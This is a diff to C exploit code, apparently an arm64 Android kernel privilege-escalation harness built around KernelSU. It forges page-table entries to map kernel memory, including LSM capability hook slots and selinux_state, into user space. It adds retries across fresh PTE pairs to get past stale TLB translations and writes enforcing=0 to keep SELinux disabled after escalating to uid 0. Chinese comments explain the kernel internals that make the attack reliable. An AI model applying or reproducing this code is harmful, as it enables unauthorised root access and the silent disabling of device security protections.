@@ -51,6 +51,7 @@
 #define KG_LINK_SELINUX_ST  0xffffffc08299a630ULL
 
 static inline void kg_dsb_ish(void) { __asm__ __volatile__("dsb ish" ::: "memory"); }
+static inline void kg_isb(void) { __asm__ __volatile__("isb" ::: "memory"); }
 static int kg_fail;
 static const char *kg_memmem(const char *hay, size_t hlen, const char *needle);
 static void kg_check(int cond, const char *name) {
@@ -331,7 +332,7 @@ static const char *kg_memmem(const char *hay, size_t hlen, const char *needle) {
     return NULL;
 }
 
-static int ksu_gate_tests(uint64_t slide, const char *tag) {
+static int ksu_gate_tests(uint64_t slide, const char *tag, volatile uint8_t *enf) {
     kg_fail = 0;
     char dir[256];
     snprintf(dir, sizeof(dir), "%s", kg_dir());
@@ -600,6 +601,18 @@ static int ksu_gate_tests(uint64_t slide, const char *tag) {
             kg_check(krc == 0 && st1 == 1, "ksud_late_load_live");
         }
 
+        /* 通道 A 的 ksud late-load 会让 KernelSU 把 SELinux 恢复为 Enforcing
+         * （dmesg: "KernelSU: Permissive SELinux, enforcing"）；随后 shell 域下的
+         * init_module / iomem / bpf / error_log 会被 SELinux 拒绝（EACCES）。
+         * 通过已映射的 selinux_state 重新置 enforcing=0 再继续后续检查。 */
+        if (enf) {
+            *enf = 0;
+            kg_dsb_ish();
+            long enf_rb = -1;
+            kg_read_int_file("/sys/fs/selinux/enforce", &enf_rb);
+            logmsg("KSUGATE re-assert enforcing=0 after channel A (readback=%ld)", enf_rb);
+        }
+
         int e2 = 0;
         long rc2 = kg_init_file(p_out, "allow_shell=1", &e2);
         char ml2[256] = {0};
@@ -738,50 +751,89 @@ static int ksu_gate_selfmap_run(volatile uint64_t *pte, uint8_t *region,
                                 int k_idx, int s_idx, uint64_t pa_base,
                                 uint64_t slide, uint64_t pte_flags, const char *tag) {
     int fails = 0;
-    logmsg("KSUGATE[%s] selfmap escalate: PTE[%d]=PA_K(0x%llx) PTE[%d]=PA_S(0x%llx)",
-           tag ? tag : "?", k_idx, (unsigned long long)(pa_base + KG_OFF_PA_K),
-           s_idx, (unsigned long long)(pa_base + KG_OFF_PA_S));
-    pte[k_idx] = (pa_base + KG_OFF_PA_K) | pte_flags;
-    pte[s_idx] = (pa_base + KG_OFF_PA_S) | pte_flags;
-    kg_dsb_ish();
-    logmsg("KSUGATE[%s] pte readback k[%d]=0x%llx s[%d]=0x%llx",
-           tag ? tag : "?", k_idx, (unsigned long long)pte[k_idx],
-           s_idx, (unsigned long long)pte[s_idx]);
     /* 严禁对伪造 PTE 做 mprotect：arm64 私有可写映射的 protection_map 是
      * PAGE_READONLY，mprotect(PROT_READ|WRITE) 后 PTE 仍是只读；随后首次写入
      * 会触发 do_wp_page->wp_page_copy，对内核页 put_page（Bad page state）、
      * 给 VMA 创建 anon_vma（fork 随之复制伪造 PTE），并让后续写落到 COW 副本。
      * 伪造 PTE 必须保持可写（PTE_DBM 置位、RDONLY 清零，AttrIndx=0 Normal WB），
      * 使写入不触发缺页、VMA 保持 anon_vma==NULL（fork 跳过该 VMA）。 */
-    volatile uint8_t *k = region + (size_t)k_idx * 0x1000;
-    volatile uint8_t *s = region + (size_t)s_idx * 0x1000;
     uint64_t exp_c0 = KG_LK_CAP_CAPABLE + slide, exp_c1 = KG_LK_SAFESETID_CAPABLE + slide;
     uint64_t exp_c2 = KG_LK_SELINUX_CAPABLE + slide, exp_c3 = KG_LK_BPF_LSM_CAPABLE + slide;
     uint64_t exp_s0 = KG_LK_CAP_CAPSET + slide, exp_s1 = KG_LK_SELINUX_CAPSET + slide;
     uint64_t exp_s2 = KG_LK_BPF_LSM_CAPSET + slide;
-    uint64_t o_c0 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0);
-    uint64_t o_c1 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1);
-    uint64_t o_c2 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_2);
-    uint64_t o_c3 = *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_3);
-    uint64_t o_s0 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_0);
-    uint64_t o_s1 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_1);
-    uint64_t o_s2 = *(volatile uint64_t *)(k + KG_SLOT_CAPSET_2);
-    uint32_t a_c0 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_0 + 8);
-    uint32_t a_c1 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_1 + 8);
-    uint32_t a_c2 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_2 + 8);
-    uint32_t a_c3 = *(volatile uint32_t *)(k + KG_SLOT_CAPABLE_3 + 8);
-    uint32_t a_s0 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_0 + 8);
-    uint32_t a_s1 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_1 + 8);
-    uint32_t a_s2 = *(volatile uint32_t *)(k + KG_SLOT_CAPSET_2 + 8);
-    uint8_t enf = *(volatile uint8_t *)(s + KG_OFF_ENFORCING);
-    logmsg("KSUGATE[%s] slots c0=0x%llx c1=0x%llx c2=0x%llx c3=0x%llx s0=0x%llx s1=0x%llx s2=0x%llx enf=%u",
-           tag ? tag : "?", (unsigned long long)o_c0, (unsigned long long)o_c1,
-           (unsigned long long)o_c2, (unsigned long long)o_c3, (unsigned long long)o_s0,
-           (unsigned long long)o_s1, (unsigned long long)o_s2, enf);
-    int slots_ok = (o_c0 == exp_c0 && o_c1 == exp_c1 && o_c2 == exp_c2 && o_c3 == exp_c3 &&
-                    o_s0 == exp_s0 && o_s1 == exp_s1 && o_s2 == exp_s2 &&
-                    a_c0 == 1 && a_c1 == 1 && a_c2 == 1 && a_c3 == 1 &&
-                    a_s0 == 1 && a_s1 == 1 && a_s2 == 1 && enf == 1);
+    /* A5 载荷把整页 512 个 PTE 都写成“有效”描述符（PTE[16i]=0xffffffff →
+     * PA 0xfffff000 AttrIndx=7；其余 PTE_zero → 零页）。若目标 VA 在写新 PTE
+     * 之前被 CPU 预取/推测 walk 过（例如自映射页 PTE[17] 的相邻页 16/18，或
+     * 门控 store 可见前越过 logmsg 的推测读取），TLB 会按旧 PTE 填出陈旧翻译：
+     * 实测 PTE[16] 间歇读到 PA 0xfffff000 的固定垃圾值（c0=0 c1=0x100000c00000
+     * c2=0x10000000000 s0=1），PTE[18] 读到零页；而远离已访问页（0/1/17/44/300）
+     * 的 PTE[256] 一直正常。对策：
+     * 1) 候选 PTE 对全部远离已访问页：(100,200)、(120,220)、(140,240)、
+     *    (160,230)、(180,250)；
+     * 2) 每对先把两个 PTE 置 0 并 DSB+ISB（使门控内的推测 walk 只看到无效
+     *    PTE，不填 TLB），logmsg（系统调用屏障）后再写 PA_K/PA_S 并 DSB+ISB；
+     * 3) 读 7 槽 + active + enforcing，全部匹配即采用；否则换下一对重试。 */
+    int cand[5][2] = { {k_idx, s_idx}, {120, 220}, {140, 240}, {160, 230}, {180, 250} };
+    int slots_ok = 0;
+    volatile uint8_t *k = NULL, *s = NULL;
+    uint64_t o_c0 = 0, o_c1 = 0, o_c2 = 0, o_c3 = 0, o_s0 = 0, o_s1 = 0, o_s2 = 0;
+    uint8_t enf = 0;
+    for (int ci = 0; ci < 5 && !slots_ok; ci++) {
+        int ki = cand[ci][0], si = cand[ci][1];
+        pte[ki] = 0;
+        pte[si] = 0;
+        kg_dsb_ish();
+        kg_isb();
+        logmsg("KSUGATE[%s] selfmap escalate: PTE[%d]=PA_K(0x%llx) PTE[%d]=PA_S(0x%llx)",
+               tag ? tag : "?", ki, (unsigned long long)(pa_base + KG_OFF_PA_K),
+               si, (unsigned long long)(pa_base + KG_OFF_PA_S));
+        pte[ki] = (pa_base + KG_OFF_PA_K) | pte_flags;
+        pte[si] = (pa_base + KG_OFF_PA_S) | pte_flags;
+        kg_dsb_ish();
+        kg_isb();
+        logmsg("KSUGATE[%s] pte readback k[%d]=0x%llx s[%d]=0x%llx",
+               tag ? tag : "?", ki, (unsigned long long)pte[ki],
+               si, (unsigned long long)pte[si]);
+        volatile uint8_t *kc = region + (size_t)ki * 0x1000;
+        volatile uint8_t *sc = region + (size_t)si * 0x1000;
+        uint64_t c0 = *(volatile uint64_t *)(kc + KG_SLOT_CAPABLE_0);
+        uint64_t c1 = *(volatile uint64_t *)(kc + KG_SLOT_CAPABLE_1);
+        uint64_t c2 = *(volatile uint64_t *)(kc + KG_SLOT_CAPABLE_2);
+        uint64_t c3 = *(volatile uint64_t *)(kc + KG_SLOT_CAPABLE_3);
+        uint64_t s0 = *(volatile uint64_t *)(kc + KG_SLOT_CAPSET_0);
+        uint64_t s1 = *(volatile uint64_t *)(kc + KG_SLOT_CAPSET_1);
+        uint64_t s2 = *(volatile uint64_t *)(kc + KG_SLOT_CAPSET_2);
+        uint32_t a0 = *(volatile uint32_t *)(kc + KG_SLOT_CAPABLE_0 + 8);
+        uint32_t a1 = *(volatile uint32_t *)(kc + KG_SLOT_CAPABLE_1 + 8);
+        uint32_t a2 = *(volatile uint32_t *)(kc + KG_SLOT_CAPABLE_2 + 8);
+        uint32_t a3 = *(volatile uint32_t *)(kc + KG_SLOT_CAPABLE_3 + 8);
+        uint32_t as0 = *(volatile uint32_t *)(kc + KG_SLOT_CAPSET_0 + 8);
+        uint32_t as1 = *(volatile uint32_t *)(kc + KG_SLOT_CAPSET_1 + 8);
+        uint32_t as2 = *(volatile uint32_t *)(kc + KG_SLOT_CAPSET_2 + 8);
+        uint8_t e = *(volatile uint8_t *)(sc + KG_OFF_ENFORCING);
+        logmsg("KSUGATE[%s] slots[PTE %d/%d] c0=0x%llx c1=0x%llx c2=0x%llx c3=0x%llx s0=0x%llx s1=0x%llx s2=0x%llx enf=%u",
+               tag ? tag : "?", ki, si, (unsigned long long)c0, (unsigned long long)c1,
+               (unsigned long long)c2, (unsigned long long)c3, (unsigned long long)s0,
+               (unsigned long long)s1, (unsigned long long)s2, e);
+        int ok = (c0 == exp_c0 && c1 == exp_c1 && c2 == exp_c2 && c3 == exp_c3 &&
+                  s0 == exp_s0 && s1 == exp_s1 && s2 == exp_s2 &&
+                  a0 == 1 && a1 == 1 && a2 == 1 && a3 == 1 &&
+                  as0 == 1 && as1 == 1 && as2 == 1 && e == 1);
+        if (ok) {
+            k = kc; s = sc; k_idx = ki; s_idx = si;
+            o_c0 = c0; o_c1 = c1; o_c2 = c2; o_c3 = c3;
+            o_s0 = s0; o_s1 = s1; o_s2 = s2;
+            enf = e;
+            slots_ok = 1;
+            if (ci > 0)
+                logmsg("KSUGATE[%s] fresh-index retry recovered slots (PTE[%d]/PTE[%d])",
+                       tag ? tag : "?", ki, si);
+        } else {
+            logmsg("KSUGATE[%s] candidate PTE[%d]/PTE[%d] mismatch, trying next",
+                   tag ? tag : "?", ki, si);
+        }
+    }
+    (void)enf;
     kg_check(slots_ok, "selfmap_slots_match_expected");
     if (!slots_ok) {
         logmsg("KSUGATE[%s] slot verification failed -> skip escalate", tag ? tag : "?");
@@ -810,7 +862,7 @@ static int ksu_gate_selfmap_run(volatile uint64_t *pte, uint8_t *region,
         kg_check(getuid() == 0 && geteuid() == 0, "uid_is_0");
         if (getuid() != 0 || geteuid() != 0) fails++;
     }
-    fails += ksu_gate_tests(slide, tag);
+    fails += ksu_gate_tests(slide, tag, s + KG_OFF_ENFORCING);
     /* 恢复 keys */
     *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_0) = o_c0;
     *(volatile uint64_t *)(k + KG_SLOT_CAPABLE_1) = o_c1;
